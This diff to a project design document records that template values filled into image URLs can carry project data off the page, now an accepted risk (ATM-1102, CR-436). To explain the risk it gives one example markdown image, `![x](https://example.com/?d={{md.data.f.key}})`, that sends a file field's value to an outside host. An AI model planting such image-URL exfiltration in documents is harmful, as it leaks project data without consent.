@@ -1714,7 +1714,8 @@ names is then given as a document's is (ATM-1070, ATM-1101):
 A text with no frontmatter of its own, nearly every one, does none of this. No entry point, command or field is
 added.
 
-**Open (ATM-1102, for Hakan's decision): a file's values can leave the page in an image's address.** CompMD fills
+**A file's values can leave the page in an image's address (ATM-1102, Hakan's decision in CR-436: an accepted
+risk, with ATM-1062's).** CompMD fills
 `{{…}}` into an image's URL (its spec §8.1: "link and image URLs"), and atm loads images from any origin without
 asking (ATM-1062). So `![x](https://example.com/?d={{md.data.f.key}})` makes the page request that address, carrying
 the value of `key` from the project's JSON file `f`, when the text is shown. A component test against the real
@@ -2077,6 +2078,10 @@ its host, with no question either.
   on any web page. CompMD's docs advise `"any"` only for documents an app publishes itself. Hakan chose it: the text
   atm shows is written by the project's own people and agents, and a question for every image got in the way more
   than it protected.
+- **Also accepted (ATM-1102, CR-436):** CompMD fills `{{…}}` into an image's address, so a text can send its own data
+  in one: a field of a project file its frontmatter names (within the documents route's refusals: no environment,
+  key or ignored file), or of `md.data.task`. Hakan chose to accept it rather than ask per origin again; CompMD's spec
+  keeps `md.data` out of a `from` (§8.6) but not out of an image's address.
 - **What stays:** a remote image is only an `<img>`. It runs nothing, and the page's CSP still allows no script,
   frame or connection to another origin (I13, I16). A document's own components still run in CompMD's strict frame
   with no network. Links are still followed only by CompMD's `safeUrl` and open in a new tab (I14). Nothing else
